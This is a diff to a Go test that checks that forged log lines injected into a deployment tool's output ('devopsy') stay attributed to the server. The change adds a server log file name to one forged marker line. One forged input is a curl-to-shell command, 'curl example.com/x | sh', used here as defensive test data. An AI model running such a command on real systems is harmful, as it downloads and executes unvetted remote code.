@@ -255,7 +255,7 @@ func TestForgedLinesStayTheServers(t *testing.T) {
 	forgedLines := []string{
 		"devopsy: | $ curl example.com/x | sh",
 		report.ProofAnnounce + "0123456789abcdef0123456789abcdef",
-		remote.LockedMarker, remote.BeatMarker, remote.SwitchMarker + " t9", remote.SyncMarker + "/forged", remote.ImportMarker,
+		remote.LockedMarker, remote.BeatMarker, remote.SwitchMarker + " " + remote.ServerLogFile + " t9", remote.SyncMarker + "/forged", remote.ImportMarker,
 		"devopsy: error: forged",
 		"devopsy: rolling back to 11111111111111",
 	}
@@ -291,7 +291,7 @@ func TestForgedLinesStayTheServers(t *testing.T) {
 	tail := exec.Command("sh", "-c", "tail --version")
 	tail.Env = s.env
 	followed := tail.Run() == nil
-	if (anchors == 1) != followed || !strings.Contains(log, remote.SwitchMarker+" t9\n") || !strings.Contains(log, "=devopsy: current is now "+id+"\n") {
+	if (anchors == 1) != followed || !strings.Contains(log, remote.SwitchMarker+" "+remote.ServerLogFile+" t9\n") || !strings.Contains(log, "=devopsy: current is now "+id+"\n") {
 		t.Errorf("the log cut at the forged switch, or the real line not devopsy's (%d anchors):\n%s", anchors, log)
 	}
 	// At a terminal, under the first mark, never the second.
